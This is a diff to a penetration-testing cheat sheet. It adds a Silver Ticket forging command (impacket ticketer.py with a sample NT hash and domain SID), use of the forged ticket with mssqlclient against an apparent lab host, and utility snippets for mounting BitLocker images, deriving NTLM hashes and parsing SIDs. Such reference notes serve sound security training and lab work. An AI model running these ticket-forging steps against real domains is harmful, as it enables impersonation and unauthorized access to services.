@@ -1243,13 +1243,18 @@ $ kerbrute userenum -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 jsmith.txt -o valid_a
 
 ### Silver Ticket
 
+```bash
+
+$ python3 ticketer.py -domain-sid S-1-5-21-1473643419-774954089-2222323452 -nthash d7e2b80507ea074ad59f152a1ba20458 -domain m0chanAD.local -spn cifs/workstation.m0chanAD.local -groups 1105  {filename}
+
+# KRB5CCNAME=/scripts/filename.ccache (the above exported file)
+
 ```
-- Using ticketer.py
+- groups flag can be used to add user to specific domain groups
+- Can be used then to connect to services
 
-$  python ticketer.py -domain-sid S-1-5-21-1473643419-774954089-2222323452 -nthash d7e2b80507ea074ad59f152a1ba20458 -domain m0chanAD.local -spn cifs/workstation.m0chanAD.local m0chan
-
-KRB5CCNAME=/scripts/m0chan.ccache (the above exported file)
-
+```bash
+$ KRB5CCNAME=mssqlsvc.ccache mssqlclient.py -no-pass -k DC01.signed.htb
 ```
 
 ### adidnsdump
@@ -1902,6 +1907,17 @@ $ cd ~/.tmux/plugins/tmux-logging/scripts && ./togle_logging.sh
 
 # General
 
+## Unix mount drives
+
+### Bash
+
+```bash
+$ sudo mkdir /media/backup_bitlocker /media/mount
+$ sudo losetup -P /dev/loop100 <your_file.vhd>
+$ sudo dislocker -v -V /dev/loop100p2 -u -- /media/backup_bitlocker
+$ sudo mount -o loop,rw /media/backup_bitlocker/dislocker-file /media/mount
+$ ls -la /media/mount
+```
 
 ## Encodings 
 
@@ -1913,12 +1929,26 @@ $ cd ~/.tmux/plugins/tmux-logging/scripts && ./togle_logging.sh
 echo -n "%22" | python3 -c "import sys; from urllib.parse import unquote; print(unquote(sys.stdin.read()));"
 ```
 
-### Powershell
+
+
+## Uznip files
+
+### zip 
+
+#### Powershell 
 
 ```powershell
 PS> Expand-Archive C:\a.zip -DestinationPath C:\a
 ```
 
+
+### zlib
+
+#### Bash
+
+```bash
+$ cat file.compressed | perl -e 'use Compress::Raw::Zlib;my $d=new Compress::Raw::Zlib::Inflate();my $o;undef $/;$d->inflate(<>,$o);print $o;'
+```
 
 ## Track linux file as it grows
 
@@ -1929,7 +1959,7 @@ PS> Expand-Archive C:\a.zip -DestinationPath C:\a
 $ tail -n 10 -f {filename}
 ```
 
-## Openssl encryption and decryption
+## Openssl encryption and decryption public/private keys
 
 ### Generate key pairs
 
@@ -1989,6 +2019,48 @@ $ openssl req -x509 -newkey rsa:4096 -keyout /tmp/key.pem -out /tmp/cert.pem -da
 - **-x509** : This option outputs a certificate instead of a certificate request.
 - **-newkey {arg}** : This option is used to generate a new private key unless -key is given.
 - **-keyout filename** : This gives the filename to write any private key to that has been newly created or read from -key
+
+## Openssl encrypt/decrypt files
+
+### encrypt file with aes56
+
+```bash
+openssl enc -aes256 -k password123 -in /tmp/backup.tgz  -out /tmp/backup.tgz.enc
+```
+
+### decrypt it
+
+```bash
+openssl enc -d -aes256 -k password123  -in backup.tgz.enc  -out ./backup.tgz
+```
+
+
+
+## Password to NTLM
+
+### Bash
+
+```bash
+$ python3 -c 'import hashlib; print(hashlib.new("md4", "{password}".encode("utf-16le")).hexdigest())'
+```
+
+
+## Parse SID from binary format
+
+- For output like this:
+
+```bash
+SQL (DOMAIN\mssqlsvc  guest@master)> SELECT SUSER_SID('DOMAIN\Domain Users');
+
+-----------------------------------------------------------   
+b'0105000000000005150000005b7bb0f398aa2245ad4a1ca401020000' 
+```
+
+```python
+>>> from impacket.dcerpc.v5.dtypes import SID
+>>> SID(bytes.fromhex('0105000000000005150000005b7bb0f398aa2245ad4a1ca401020000')).formatCanonical()
+'S-1-5-21-4088429403-1159899800-2753317549-513'
+```
 
 
 # Blue-Teaming
